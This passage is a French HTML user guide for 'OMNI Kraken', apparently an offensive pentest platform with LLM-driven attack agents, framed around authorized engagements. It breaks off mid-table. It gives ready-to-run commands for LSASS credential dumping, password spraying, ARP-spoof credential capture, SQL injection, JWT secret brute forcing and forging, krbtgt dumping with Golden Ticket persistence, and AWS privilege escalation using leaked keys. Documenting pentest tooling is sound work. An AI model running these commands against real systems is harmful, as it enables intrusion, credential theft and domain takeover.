@@ -1,0 +1,650 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<title>OMNI Kraken · Guide d'utilisation (pentester senior)</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&family=Space+Grotesk:wght@400;500;700&display=swap" rel="stylesheet">
+<style>
+:root {
+  --fg: #0f172a; --fg2: #334155; --dim: #64748b; --bg: #fafbfd; --card: #fff;
+  --br: #e2e8f0; --cyan: #0891b2; --violet: #7c3aed; --pink: #db2777;
+  --code-bg: #0f172a; --code-fg: #e2e8f0; --amber: #d97706; --green: #059669; --red: #dc2626;
+  --font: 'Inter', -apple-system, sans-serif;
+  --font-display: 'Space Grotesk', 'Inter', sans-serif;
+  --mono: 'JetBrains Mono', monospace;
+}
+* { box-sizing: border-box; margin: 0; padding: 0; }
+body {
+  font-family: var(--font); color: var(--fg); background: var(--bg);
+  line-height: 1.6; font-size: 14px;
+}
+.wrap { max-width: 920px; margin: 0 auto; padding: 50px 40px; }
+
+/* Header */
+header.doc-head {
+  border-bottom: 2px solid var(--fg);
+  padding-bottom: 20px; margin-bottom: 36px;
+  display: flex; justify-content: space-between; align-items: flex-end; gap: 20px; flex-wrap: wrap;
+}
+.doc-head h1 {
+  font-family: var(--font-display); font-weight: 700;
+  font-size: 32px; letter-spacing: -0.02em;
+  background: linear-gradient(90deg, #1e1b4b, var(--cyan));
+  -webkit-background-clip: text; background-clip: text; color: transparent;
+}
+.doc-head .subtitle { color: var(--dim); font-size: 13px; margin-top: 4px; }
+.doc-head .meta {
+  font-family: var(--mono); font-size: 11px;
+  color: var(--dim); text-align: right;
+}
+
+/* Audience banner */
+.audience {
+  background: linear-gradient(135deg, #0f172a, #1e1b4b);
+  color: #e2e8f0;
+  padding: 20px 24px; border-radius: 12px;
+  margin-bottom: 36px;
+  font-size: 13px;
+}
+.audience b { color: #67e8f9; }
+
+/* TOC */
+.toc {
+  background: var(--card); border: 1px solid var(--br);
+  border-radius: 10px; padding: 16px 20px; margin-bottom: 36px;
+}
+.toc h2 { font-size: 11px; letter-spacing: 0.15em; color: var(--dim); font-weight: 700; margin-bottom: 10px; text-transform: uppercase; }
+.toc ol { padding-left: 20px; columns: 2; column-gap: 24px; }
+.toc li { font-size: 12.5px; padding: 3px 0; break-inside: avoid; }
+.toc a { color: var(--fg2); text-decoration: none; }
+.toc a:hover { color: var(--cyan); }
+
+/* Sections */
+h2.sec {
+  font-family: var(--font-display);
+  font-size: 22px; font-weight: 700; letter-spacing: -0.015em;
+  margin: 44px 0 14px;
+  padding-bottom: 6px;
+  border-bottom: 1px solid var(--br);
+  display: flex; align-items: center; gap: 10px;
+}
+h2.sec::before {
+  content: ""; width: 4px; height: 24px; border-radius: 2px;
+  background: linear-gradient(180deg, var(--cyan), var(--violet));
+}
+h3.sub {
+  font-family: var(--font-display);
+  font-size: 16px; font-weight: 700;
+  margin: 24px 0 8px; color: var(--fg);
+}
+p { margin: 8px 0; color: var(--fg2); }
+p.lead { font-size: 15px; color: var(--fg); margin-bottom: 14px; }
+
+/* Module blocks */
+.mod {
+  background: var(--card); border: 1px solid var(--br);
+  border-left: 3px solid var(--cyan);
+  border-radius: 8px;
+  padding: 14px 18px;
+  margin: 12px 0;
+  break-inside: avoid;
+}
+.mod-head {
+  display: flex; justify-content: space-between; align-items: baseline; gap: 10px;
+  margin-bottom: 6px; flex-wrap: wrap;
+}
+.mod-title { font-weight: 700; font-size: 14px; color: var(--fg); }
+.mod-route {
+  font-family: var(--mono); font-size: 11px;
+  color: var(--cyan); background: #ecfeff; padding: 2px 8px; border-radius: 4px;
+}
+.mod-purpose {
+  font-size: 12.5px; color: var(--fg2);
+  margin-bottom: 8px;
+}
+.mod-when {
+  font-size: 11.5px; color: var(--violet);
+  font-weight: 600;
+  padding: 6px 10px;
+  background: #faf5ff; border-radius: 4px;
+  margin: 6px 0;
+}
+.mod-when::before { content: "→ Quand l'utiliser : "; font-weight: 700; }
+
+/* Code blocks */
+pre {
+  background: var(--code-bg); color: var(--code-fg);
+  padding: 12px 14px; border-radius: 8px;
+  overflow-x: auto;
+  font-family: var(--mono); font-size: 11.5px; line-height: 1.55;
+  margin: 8px 0;
+}
+pre code { background: none; color: inherit; padding: 0; font-size: inherit; }
+code {
+  background: #f1f5f9; color: var(--violet);
+  padding: 1px 6px; border-radius: 3px;
+  font-family: var(--mono); font-size: 12px;
+}
+/* Shell hints */
+pre.shell::before {
+  content: "$ "; color: #64748b; user-select: none;
+}
+pre.http::before {
+  content: "HTTP "; color: #a78bfa; font-weight: 700; user-select: none;
+}
+
+/* Tables */
+table {
+  width: 100%; border-collapse: collapse;
+  margin: 12px 0; font-size: 12.5px;
+  background: var(--card); border: 1px solid var(--br);
+  border-radius: 8px; overflow: hidden;
+}
+th, td { padding: 8px 12px; text-align: left; border-bottom: 1px solid var(--br); }
+th { background: #f8fafc; font-size: 11px; font-weight: 700; color: var(--dim); text-transform: uppercase; letter-spacing: 0.05em; }
+td { color: var(--fg2); }
+td code { font-size: 11px; }
+
+/* Callout */
+.callout {
+  background: #fffbeb;
+  border-left: 3px solid var(--amber);
+  padding: 10px 14px;
+  border-radius: 4px;
+  margin: 12px 0;
+  font-size: 12.5px;
+}
+.callout b { color: var(--amber); }
+
+.danger {
+  background: #fef2f2;
+  border-left: 3px solid var(--red);
+  padding: 10px 14px;
+  border-radius: 4px;
+  margin: 12px 0;
+  font-size: 12.5px;
+}
+.danger b { color: var(--red); }
+
+.success {
+  background: #ecfdf5;
+  border-left: 3px solid var(--green);
+  padding: 10px 14px;
+  border-radius: 4px;
+  margin: 12px 0;
+  font-size: 12.5px;
+}
+
+/* Scenario cards */
+.scenario {
+  background: linear-gradient(135deg, #f0f9ff, #faf5ff);
+  border: 1px solid var(--br);
+  border-radius: 10px;
+  padding: 16px 18px;
+  margin: 16px 0;
+  break-inside: avoid;
+}
+.scenario-head {
+  font-weight: 700; font-size: 14px; color: var(--fg);
+  margin-bottom: 6px;
+  display: flex; justify-content: space-between; align-items: center; gap: 10px;
+}
+.scenario-badge {
+  font-size: 9.5px; font-weight: 700; letter-spacing: 0.1em;
+  background: var(--fg); color: #fff;
+  padding: 2px 8px; border-radius: 999px;
+  text-transform: uppercase; font-family: var(--mono);
+}
+.scenario-target {
+  font-family: var(--mono); font-size: 11.5px; color: var(--cyan);
+  margin-bottom: 6px;
+}
+.scenario-steps ol { padding-left: 20px; margin: 8px 0; }
+.scenario-steps li { font-size: 12.5px; padding: 3px 0; }
+.scenario-outcome {
+  font-size: 12px; color: var(--green); font-weight: 600;
+  margin-top: 8px; padding-top: 8px; border-top: 1px solid var(--br);
+}
+.scenario-outcome::before { content: "✓ Résultat : "; font-weight: 700; }
+
+/* Footer */
+footer.doc-foot {
+  margin-top: 60px;
+  padding-top: 20px;
+  border-top: 1px solid var(--br);
+  font-size: 11.5px; color: var(--dim);
+  display: flex; justify-content: space-between; flex-wrap: wrap; gap: 10px;
+}
+
+/* Print */
+@media print {
+  body { font-size: 11px; }
+  .wrap { padding: 20px; }
+  h2.sec { page-break-after: avoid; }
+  .mod, .scenario { page-break-inside: avoid; }
+  pre { font-size: 9.5px; }
+}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<header class="doc-head">
+  <div>
+    <h1>🐙 OMNI Kraken · Guide pentester</h1>
+    <div class="subtitle">Comment utiliser la plateforme concrètement — zéro blabla, cibles réelles, commandes ready-to-run</div>
+  </div>
+  <div class="meta">
+    Version v12<br>
+    pour pentesters confirmés<br>
+    maj 2026-11-07
+  </div>
+</header>
+
+<div class="audience">
+  <b>Audience :</b> pentesters confirmés, bug hunters, red teamers, chercheurs sécurité. <b>Pré-requis :</b> tu sais déjà ce que fait Nmap, Burp, Nuclei, impacket, Metasploit. <b>Ce guide ne t'apprend pas à pentester</b> — il te montre où est quoi dans OMNI, quand appeler quoi, et comment chaîner les modules pour ne pas perdre de temps.
+</div>
+
+<div class="toc">
+  <h2>📑 Table des matières</h2>
+  <ol>
+    <li><a href="#arch">Architecture (7 hubs)</a></li>
+    <li><a href="#startup">Démarrage</a></li>
+    <li><a href="#mission">Mission Control</a></li>
+    <li><a href="#studio">Studio (par tâche)</a></li>
+    <li><a href="#labs">Labs (sandbox)</a></li>
+    <li><a href="#agents">Agents seniors</a></li>
+    <li><a href="#api">API backend</a></li>
+    <li><a href="#scenarios">Scénarios réels</a></li>
+    <li><a href="#chainage">Chaînage d'outils</a></li>
+    <li><a href="#env">Environnement & clés</a></li>
+    <li><a href="#limits">Limites connues</a></li>
+    <li><a href="#cheat">Cheatsheet</a></li>
+  </ol>
+</div>
+
+<h2 class="sec" id="arch">1. Architecture (7 hubs)</h2>
+<p class="lead">La UI est organisée en 7 hubs cliquables en haut. Toute la logique métier est dans <code>modules/</code>, exposée via HTTP sur <code>/api/*</code>. Tu peux tout faire en CLI avec <code>curl</code> sans UI.</p>
+
+<table>
+<tr><th>Hub</th><th>Rôle</th><th>Quand y aller</th></tr>
+<tr><td><b>Mission</b></td><td>Entrée principale, "déchaîne le Kraken" en 3 clics</td><td>Nouveau test · cible + objectif + lancer</td></tr>
+<tr><td><b>Studio</b></td><td>Les 137 outils rangés par <b>tâche</b> (Recon, Exploit, Post-ex, Crack, Cloud, Mobile, Network)</td><td>Tu sais ce que tu veux faire mais pas quel outil utiliser</td></tr>
+<tr><td><b>Labs</b></td><td>18 sandbox individuels pour jouer avec un outil isolé</td><td>Tester un payload, débugger, étudier un comportement</td></tr>
+<tr><td><b>Arsenal</b></td><td>Catalogue filtrable des 137 outils installés</td><td>Chercher un outil par nom, voir état d'installation</td></tr>
+<tr><td><b>Résultats</b></td><td>Findings + sessions consolidés</td><td>Revoir ce qui a été trouvé</td></tr>
+<tr><td><b>Rapports</b></td><td>JSON / Markdown / HTML générés</td><td>Download rapport avant livraison client</td></tr>
+<tr><td><b>Guides</b></td><td>Tutos par cas d'usage</td><td>Rappel rapide sur un workflow</td></tr>
+</table>
+
+<div class="callout"><b>Astuce :</b> <code>Ctrl+K</code> ouvre une command palette qui atteint toutes les anciennes vues (nmap, sniffer, hashcrack, etc.) même si elles ne sont plus dans la topnav.</div>
+
+<h2 class="sec" id="startup">2. Démarrage</h2>
+<pre class="shell">cd /home/mass/pentest/omni
+./control.sh start          # lance bot + GUI port 3000
+# OU
+PORT=3099 node omni-gui.js  # juste la GUI sur un autre port</pre>
+<p>Puis ouvrir <code>http://localhost:3000</code> (ou 3099).</p>
+
+<p>Thème clair par défaut. Toggle lune en haut à droite pour passer en dark cyberpunk 2050.</p>
+
+<h3 class="sub">Vérifier que tout est en place</h3>
+<pre class="shell">curl -s http://localhost:3000/api/tools/audit | jq .healthy</pre>
+<p>Attendu : <code>10</code> sur 10 modules sains.</p>
+
+<h2 class="sec" id="mission">3. Mission Control — hub d'accueil</h2>
+<p class="lead">Première chose à voir. Un hero Kraken + launcher cible + objectif. Choisis l'objectif, clique "LANCER LA MISSION", OMNI enchaîne tout.</p>
+
+<h3 class="sub">8 objectifs disponibles</h3>
+<table>
+<tr><th>Objectif</th><th>Durée</th><th>Chaîne engagée</th></tr>
+<tr><td>🎯 Pentest Full-Scope</td><td>~45 min</td><td>Subfinder → Nmap → Nuclei → Metasploit → MassCrack → report</td></tr>
+<tr><td>🕸️ Web Application</td><td>~25 min</td><td>HTTPx → FFUF → SQLMap → XSStrike → report</td></tr>
+<tr><td>🔍 Reconnaissance OSINT</td><td>~10 min</td><td>Subfinder + WHOIS + HTTPx + Nmap top1000</td></tr>
+<tr><td>🔐 Hash & Credentials</td><td>~20 min</td><td>Extract → identify → Hashcat → Hydra validate</td></tr>
+<tr><td>☁️ Cloud AWS Audit</td><td>~30 min</td><td>IAM enum → S3 → Scout → Pacu priv-esc → EC2 metadata</td></tr>
+<tr><td>📱 Mobile APK Reverse</td><td>~35 min</td><td>APKTool → Jadx → MobSF → Frida hook</td></tr>
+<tr><td>📡 WiFi / MITM</td><td>~20 min</td><td>airodump → aireplay → hashcat → bettercap</td></tr>
+<tr><td>🧭 Forensic Hunt</td><td>~15 min</td><td>Browser forensics + config-hunter + wallet-hunter + triage</td></tr>
+</table>
+
+<div class="mod">
+<div class="mod-head"><div class="mod-title">AUDITOR · agent externe</div><div class="mod-route">POST /api/auditor/review</div></div>
+<div class="mod-purpose">Analyse OMNI lui-même du point de vue d'un chef de mission red team indépendant. Score 12 domaines (XSS, brute force, crypto, bypass, exfil, access, logs, post-ex, 0-day, red team...). Produit TOP 8 recommandations priorisées.</div>
+<div class="mod-when">décider sur quoi concentrer tes prochaines sessions / audit des trous dans ta plateforme</div>
+</div>
+
+<h2 class="sec" id="studio">4. Studio — outils rangés par tâche</h2>
+<p class="lead">7 cards tâches. Chaque card expose 3 niveaux : <b>paires</b> (binômes pré-chaînés), <b>scripts rapides</b> (recettes 1-clic), <b>outils individuels</b> (ouvre la vue dédiée).</p>
+
+<h3 class="sub">🔍 Reconnaissance</h3>
+<div class="mod">
+<div class="mod-head"><div class="mod-title">Pair Subfinder + HTTPx</div></div>
+<div class="mod-purpose">Énumère tous les sous-domaines publics d'une marque (passif OSINT multi-sources) puis probe HTTP pour voir lesquels sont vivants + techno détectée.</div>
+<div class="mod-when">début de mission externe, mapping de surface d'attaque</div>
+<pre class="shell">subfinder -d acme.com -silent | httpx -title -tech-detect -status-code -ip</pre>
+</div>
+
+<div class="mod">
+<div class="mod-head"><div class="mod-title">Pair Nmap + Nuclei</div></div>
+<div class="mod-purpose">Scan ports + version detection, puis Nuclei matche automatiquement les CVE connues sur chaque service.</div>
+<div class="mod-when">cible unique avec IP connue, chercher les RCE pre-auth exploitables</div>
+<pre class="shell">nmap -sV -T4 -p- --min-rate 1000 -oN scan.txt target.com
+nuclei -u target.com -severity critical,high -t http/</pre>
+</div>
+
+<h3 class="sub">💉 Exploitation Web</h3>
+<div class="mod">
+<div class="mod-head"><div class="mod-title">Pair Burp + SQLMap</div></div>
+<div class="mod-purpose">Burp intercepte le trafic authentifié → SQLMap replay avec cookies + session, lève les SQLi aveugles et union-based.</div>
+<div class="mod-when">appli web avec auth, suspicion SQLi, besoin de session persistante</div>
+<pre class="shell">sqlmap -r request.txt --batch --level 5 --risk 3 --tamper=space2comment,between</pre>
+</div>
+
+<div class="mod">
+<div class="mod-head"><div class="mod-title">Pair FFUF + XSStrike</div></div>
+<div class="mod-purpose">FFUF trouve endpoints et params cachés → XSStrike mute les payloads selon le contexte (HTML, attr, JS) + bypass filtres.</div>
+<div class="mod-when">surface web connue, chercher XSS reflected/DOM avec WAF actif</div>
+<pre class="shell">ffuf -u https://target.com/FUZZ -w raft-medium.txt -mc 200,301,302,403
+xsstrike -u "https://target.com/search?q=X" --crawl</pre>
+</div>
+
+<h3 class="sub">🪄 Post-exploitation</h3>
+<div class="mod">
+<div class="mod-head"><div class="mod-title">Pair Metasploit + Mimikatz</div></div>
+<div class="mod-purpose">Meterpreter shell sur Windows → Mimikatz dump LSASS + SAM + DPAPI → credentials en clair ou hash NTLM pour Pass-the-Hash.</div>
+<div class="mod-when">tu as un shell SYSTEM, besoin de pivoter avec credentials</div>
+<pre class="shell">msfconsole> use post/windows/gather/credentials/mimikatz_dump
+load kiwi; kiwi_cmd "sekurlsa::logonpasswords"</pre>
+</div>
+
+<div class="mod">
+<div class="mod-head"><div class="mod-title">Pair BloodHound + CrackMapExec</div></div>
+<div class="mod-purpose">BloodHound cartographie les paths vers Domain Admin via ACL → CrackMapExec execute les commandes en masse sur le domaine (login, shell, dump, pivot).</div>
+<div class="mod-when">AD compromise, besoin de trouver le chemin le plus court vers DA</div>
+<pre class="shell">bloodhound-python -u user -p pass -d corp.local -c all
+nxc smb corp.local -u users.txt -p 'Winter2026!' --continue-on-success</pre>
+</div>
+
+<h3 class="sub">🔓 Crack & Hash</h3>
+<div class="mod">
+<div class="mod-head"><div class="mod-title">Pair Hashcat + Hydra</div></div>
+<div class="mod-purpose">Hash NTLM dumpé → Hashcat avec rockyou + rules dive → password découvert → Hydra teste sur RDP/SSH/HTTP du domaine.</div>
+<div class="mod-when">post-dump, valider si un password craqué fonctionne ailleurs</div>
+<pre class="shell">hashcat -m 1000 -a 0 ntlm.txt rockyou.txt -r rules/dive.rule
+hydra -L users.txt -P cracked.txt -t 4 ssh://10.0.0.10</pre>
+</div>
+
+<h3 class="sub">☁️ Cloud & Infra</h3>
+<div class="mod">
+<div class="mod-head"><div class="mod-title">Pair ScoutSuite + Pacu</div></div>
+<div class="mod-purpose">ScoutSuite génère un audit HTML complet multi-services (S3, IAM, EC2, RDS...) → Pacu exécute les modules de priv-esc IAM identifiés.</div>
+<div class="mod-when">tu as des creds AWS, besoin de vérifier la posture et chercher l'escalade</div>
+<pre class="shell">scout aws --profile client-aws
+pacu> set_keys profile=client-aws
+pacu> run iam__privesc_scan</pre>
+</div>
+
+<h3 class="sub">📡 Network & MITM</h3>
+<div class="mod">
+<div class="mod-head"><div class="mod-title">Pair Bettercap + Wireshark</div></div>
+<div class="mod-purpose">Bettercap ARP-spoof le gateway → tout le trafic passe par nous → Wireshark analyse en direct (creds HTTP, cookies, DNS leak).</div>
+<div class="mod-when">pentest interne, pas de domain admin encore, besoin de capturer credentials</div>
+<pre class="shell">bettercap -iface eth0 -eval "set arp.spoof.targets 10.0.0.0/24; arp.spoof on; net.sniff on"</pre>
+</div>
+
+<h2 class="sec" id="labs">5. Labs — sandbox individuels</h2>
+<p class="lead">18 labs autonomes pour tester un outil sans lancer de workflow.</p>
+
+<div class="mod">
+<div class="mod-head"><div class="mod-title">🍪 Cookie Lab</div><div class="mod-route">/api/cookielab/*</div></div>
+<div class="mod-purpose">Parse cookies, forge HMAC Express, brute secret, JWT HS256 brute-force. Tout offline — aucun paquet vers la cible.</div>
+<div class="mod-when">tu interceptes un cookie session chiffré ou un JWT, vérifier si secret faible (124ms pour 10 candidats)</div>
+<pre class="shell"># Brute secret JWT
+curl -X POST localhost:3000/api/cookielab/jwt-secret-brute \
+  -d '{"token":"eyJ...","secrets":["secret","admin","password"]}'</pre>
+</div>
+
+<div class="mod">
+<div class="mod-head"><div class="mod-title">⚙️ John & Hydra Lab</div><div class="mod-route">/api/hashlab/*</div></div>
+<div class="mod-purpose">Sessions John the Ripper + Hydra multi-protocole avec persistence. Reprise si crash, limitation CPU/GPU, format auto-detect.</div>
+<div class="mod-when">brute long qui doit tourner plusieurs heures/jours avec reprise</div>
+</div>
+
+<div class="mod">
+<div class="mod-head"><div class="mod-title">🔢 Crypto Suite Pro</div><div class="mod-route">/api/cryptosuite/*</div></div>
+<div class="mod-purpose">RSA (factorisation, parité, Fermat), AES (mode detection, padding oracle helper), HMAC, TOTP, X509 parsing, rainbow tables.</div>
+<div class="mod-when">challenge CTF crypto, vérifier force chiffrement client, forger TOTP</div>
+</div>
+
+<div class="mod">
+<div class="mod-head"><div class="mod-title">🔐 Crypto & Ciphers (CryptoLab)</div><div class="mod-route">/api/cryptolab/*</div></div>
+<div class="mod-purpose">Chiffrements classiques (César, Vigenère, substitution), hash generators MD5/SHA, password analyzer entropy, JWT decoder.</div>
+<div class="mod-when">décoder vite un JWT suspect, vérifier force password avant reporting</div>
+</div>
+
+<div class="mod">
+<div class="mod-head"><div class="mod-title">🌐 Web Kit Lab</div><div class="mod-route">/api/webkit/*</div></div>
+<div class="mod-purpose">curl avec headers custom, status check, techno detect, requête POST personnalisée. Alternative légère à Burp pour tests rapides.</div>
+<div class="mod-when">tester une requête HTTP avec un header custom sans ouvrir Burp</div>
+</div>
+
+<div class="mod">
+<div class="mod-head"><div class="mod-title">🔌 TCP Kit Raw</div><div class="mod-route">/api/tcpkit/*</div></div>
+<div class="mod-purpose">TCP listen + connect bruts, banner grab manuel. Utile sur port non-HTTP exotique.</div>
+<div class="mod-when">service inconnu sur port 31337, besoin de voir le banner / tester un handshake</div>
+</div>
+
+<div class="mod">
+<div class="mod-head"><div class="mod-title">🛠️ Toolbox</div><div class="mod-route">/api/toolbox/*</div></div>
+<div class="mod-purpose">DNS lookup, WHOIS, SSL certificate check, encode/decode (base64, URL, hex), payload generator (msfvenom wrapper), hash gen, port scan rapide.</div>
+<div class="mod-when">le quotidien — encoder un payload, résoudre un DNS, vérifier un cert</div>
+</div>
+
+<div class="mod">
+<div class="mod-head"><div class="mod-title">🐙 KRAKEN v11</div><div class="mod-route">/api/v6/start?mode=full</div></div>
+<div class="mod-purpose">Orchestrateur multi-vecteur. Lance en parallèle web + réseau + API sur une même cible.</div>
+<div class="mod-when">time-boxed engagement, besoin de couvrir large sans micro-manager</div>
+</div>
+
+<div class="mod">
+<div class="mod-head"><div class="mod-title">🏆 Campagne Auto</div><div class="mod-route">/api/campaign/start</div></div>
+<div class="mod-purpose">8 agents coordonnés par un strategist LLM. Pentest end-to-end autonome avec rapport HTML final livrable.</div>
+<div class="mod-when">audit externe en roue libre, livrer un premier rapport brut en 1 heure</div>
+</div>
+
+<h2 class="sec" id="agents">6. Agents seniors (cogite pentester)</h2>
+<p class="lead">4 personas qui raisonnent à partir du contexte (URL, services, fingerprint) et produisent du contenu ready-to-run. Heuristique en 5-10ms, amplification LLM optionnelle.</p>
+
+<table>
+<tr><th>Agent</th><th>Focus</th><th>Produit</th></tr>
+<tr><td><b>SHADOW</b></td><td>Web offensif (XSS, SQLi, SSTI, SSRF, IDOR, GraphQL)</td><td>attack_recipes + payloads + ssti_catalog + jwt_attacks + ssrf_payloads</td></tr>
+<tr><td><b>CIPHER</b></td><td>Infra / CVE / AD / privesc</td><td>matched_cves + service_playbooks + default_creds + privesc_catalog + ad_attacks + recon_commands</td></tr>
+<tr><td><b>ORACLE</b></td><td>Threat analyst, CVSS, remediation</td><td>executive_summary + findings_scored + attack_graph + remediation_plan</td></tr>
+<tr><td><b>AUDITOR</b></td><td>Chef mission red team indépendant</td><td>score 12 domaines + verdict + TOP 8 recommandations (sur OMNI lui-même)</td></tr>
+</table>
+
+<pre class="http">POST /api/agents/senior/trio
+Content-Type: application/json
+
+{
+  "context": {
+    "target": "https://bank.internal/portal?user=admin",
+    "services": ["openssh 8.2","log4j 2.14","apache 2.4.49"],
+    "os": "linux",
+    "waf": "cloudflare",
+    "framework": "angular"
+  },
+  "llm": false,
+  "probe": true,
+  "probeMode": "quick"
+}</pre>
+
+<p>Renvoie <code>synthesis</code> (consensus, kill chain, top priorities) + les 3 agents détaillés + <code>probed</code> (vraie recon live si <code>probe:true</code>).</p>
+
+<div class="callout"><b>Perf :</b> heuristique seule &lt; 10ms. Probe + heuristique &lt; 1.1s. LLM OpenRouter ajouté +4s. En prod terrain : <code>llm:false</code> par défaut, c'est déjà actionnable.</div>
+
+<h2 class="sec" id="api">7. API backend (endpoints principaux)</h2>
+
+<table>
+<tr><th>Catégorie</th><th>Endpoints</th></tr>
+<tr><td>Mission</td><td><code>GET /api/mission/{objectives,pairs,playbook/:id}</code> · <code>POST /api/mission/plan</code></td></tr>
+<tr><td>XSS Arsenal</td><td><code>GET /api/xss/{arsenal,stats,categories}</code> · <code>POST /api/xss/{generate,mutate,score}</code></td></tr>
+<tr><td>CVE DB</td><td><code>GET /api/cve/{search,os/:os,severity/:sev,product/:prod,public-exploit,:id,stats}</code> · <code>POST /api/cve/match</code></td></tr>
+<tr><td>Knowledge Base</td><td><code>GET /api/kb/{stats,credentials/:svc,paths/:cat,misconfig/:svc,privesc/:os,ad-attacks,web-exploits,hash-types}</code></td></tr>
+<tr><td>Live Probe</td><td><code>POST /api/probe</code> · <code>POST /api/probe/{http,ports,paths}</code></td></tr>
+<tr><td>Agents</td><td><code>GET /api/agents/senior</code> · <code>POST /api/agents/senior/{shadow,cipher,oracle}/think</code> · <code>POST /api/agents/senior/trio</code></td></tr>
+<tr><td>Research</td><td><code>GET /api/research?q=...&src=local,nvd,ghsa</code></td></tr>
+<tr><td>Auditor</td><td><code>GET /api/auditor/{persona,domains,review,domain/:id}</code></td></tr>
+<tr><td>Report</td><td><code>POST /api/report/clear/{build,markdown,html,save}</code></td></tr>
+<tr><td>Cookie Lab</td><td><code>POST /api/cookielab/{parse,forge-sign,verify-sign,brute-secret,jwt-secret-brute,brute-session}</code></td></tr>
+<tr><td>Tool Health</td><td><code>GET /api/tools/{stats,health,audit,inventory}</code></td></tr>
+<tr><td>Engines</td><td><code>POST /api/v6/start</code> (KRAKEN/PHANTOM) · <code>POST /api/campaign/start</code></td></tr>
+</table>
+
+<h2 class="sec" id="scenarios">8. Scénarios réels (cibles concrètes)</h2>
+
+<div class="scenario">
+<div class="scenario-head"><span>Scénario 1 — Bug bounty external HackerOne program</span><span class="scenario-badge">EXTERNAL · OSINT</span></div>
+<div class="scenario-target">Target : acme.h1-program.com (programme privé autorisé)</div>
+<div class="scenario-steps"><ol>
+<li>Mission > choisir "🔍 Reconnaissance OSINT" avec target <code>acme.h1-program.com</code></li>
+<li>Laisser Subfinder + HTTPx tourner (10 min). Noter les 30+ sous-domaines actifs.</li>
+<li>Pour chaque sous-domaine intéressant : <code>POST /api/agents/senior/trio</code> avec <code>probe:true</code></li>
+<li>Filtrer les findings par <code>severity=critical</code>. Prioriser ceux avec <code>exploit_public=true</code>.</li>
+<li>Pour les XSS suspects : Studio > Exploitation Web > Pair FFUF+XSStrike</li>
+<li>Rapport : <code>POST /api/report/clear/save</code> → export HTML + Markdown + JSON</li>
+</ol></div>
+<div class="scenario-outcome">rapport prêt pour soumission H1 en 2h max, findings consolidés, CVSS auto</div>
+</div>
+
+<div class="scenario">
+<div class="scenario-head"><span>Scénario 2 — Pentest interne AD, access shell user</span><span class="scenario-badge">INTERNAL · AD</span></div>
+<div class="scenario-target">Target : corp.local (contrôleur domaine 10.0.0.10, user <code>bob</code> compromis)</div>
+<div class="scenario-steps"><ol>
+<li>Studio > Post-exploitation > Pair BloodHound + CrackMapExec</li>
+<li>Lancer <code>bloodhound-python -u bob -p 'Winter2026!' -d corp.local -c all</code></li>
+<li>Importer le JSON dans BloodHound UI, chercher "Shortest Path to Domain Admins"</li>
+<li>Si <code>bob</code> a droit GenericAll sur un groupe : exploiter via <code>bloodyAD</code></li>
+<li>Pour AS-REP roasting : <code>/api/kb/ad-attacks</code> → copier la commande <code>impacket-GetNPUsers</code></li>
+<li>Hash obtenu → Studio > Crack & Hash > Pair Hashcat+Hydra (mode 18200)</li>
+<li>Password craqué + autre user → relance BloodHound avec nouveau contexte</li>
+<li>Jusqu'à DA → <code>impacket-secretsdump -just-dc</code> → dump krbtgt → Golden Ticket</li>
+</ol></div>
+<div class="scenario-outcome">domaine compromis en 3-4h, hashes NTDS.dit dumpés, Golden Ticket forgé pour persistance</div>
+</div>
+
+<div class="scenario">
+<div class="scenario-head"><span>Scénario 3 — Web app PHP legacy avec params GET</span><span class="scenario-badge">WEB · SQLi</span></div>
+<div class="scenario-target">Target : <code>http://testphp.vulnweb.com/artists.php?artist=1</code> (Acunetix test, autorisée)</div>
+<div class="scenario-steps"><ol>
+<li>Trio senior probe : <code>POST /api/agents/senior/trio {"context":{"target":"http://testphp.vulnweb.com/artists.php?artist=1"},"probe":true}</code></li>
+<li>Lire <code>shadow.attack_recipes</code> — contient déjà la commande SQLMap avec <code>-p artist --level 5</code></li>
+<li>Copier-coller la commande dans le terminal. SQLMap dump la DB.</li>
+<li>Pour XSS : Labs > Cookie Lab > tester si session cookie faible (c'est du PHP, probable PHPSESSID)</li>
+<li>Rapport minimal : <code>POST /api/report/clear/markdown</code> avec les findings</li>
+</ol></div>
+<div class="scenario-outcome">SQLi confirmée + dump users + rapport Markdown en 15 min</div>
+</div>
+
+<div class="scenario">
+<div class="scenario-head"><span>Scénario 4 — JWT intercepté, suspicion secret faible</span><span class="scenario-badge">CRYPTO · JWT</span></div>
+<div class="scenario-target">Un JWT HS256 capturé dans Authorization header d'une API cible</div>
+<div class="scenario-steps"><ol>
+<li>Labs > Cookie Lab > JWT secret brute</li>
+<li>Préparer wordlist : <code>head -10000 /usr/share/wordlists/rockyou.txt &gt; wl.txt</code></li>
+<li>Convertir en JSON array : <code>python3 -c "import json;print(json.dumps(open('wl.txt').read().split()))"</code></li>
+<li>POST au endpoint avec le token + l'array de secrets</li>
+<li>Si <code>cracked:true</code> → forger un nouveau JWT avec <code>admin:true</code> et le secret trouvé</li>
+<li>Replay dans Burp pour valider privilege escalation</li>
+</ol></div>
+<div class="scenario-outcome">privilege escalation JWT en moins de 2 min pour secrets top 10k</div>
+</div>
+
+<div class="scenario">
+<div class="scenario-head"><span>Scénario 5 — AWS misconfig (après creds leak)</span><span class="scenario-badge">CLOUD · AWS</span></div>
+<div class="scenario-target">Set de clés AWS trouvé dans un dépôt GitHub public du client</div>
+<div class="scenario-steps"><ol>
+<li>Configurer : <code>aws configure --profile client-leak</code> (coller access + secret)</li>
+<li>Vérifier qui on est : <code>aws sts get-caller-identity --profile client-leak</code></li>
+<li>Mission > Cloud AWS Audit → lance ScoutSuite automatiquement</li>
+<li>Pendant ce temps, Pacu manuellement : <code>pacu > import_keys client-leak; run iam__privesc_scan</code></li>
+<li>Si priv-esc détectée : <code>run iam__privesc_scan --offline</code> pour voir les options</li>
+<li>Si bucket S3 public trouvé : <code>aws s3 ls s3://nom-bucket/ --no-sign-request</code></li>
+</ol></div>
+<div class="scenario-outcome">escalade jusqu'à AdministratorAccess si policy permissive, inventaire complet des buckets exposés</div>
+</div>
+
+<h2 class="sec" id="chainage">9. Chaînage d'outils (l'approche pentester)</h2>
+<p>OMNI organise les outils en <b>paires</b> où l'un alimente l'autre. Le vrai gain est là, pas dans l'outil isolé.</p>
+
+<table>
+<tr><th>Trouvaille</th><th>Outil suivant</th><th>Commande type</th></tr>
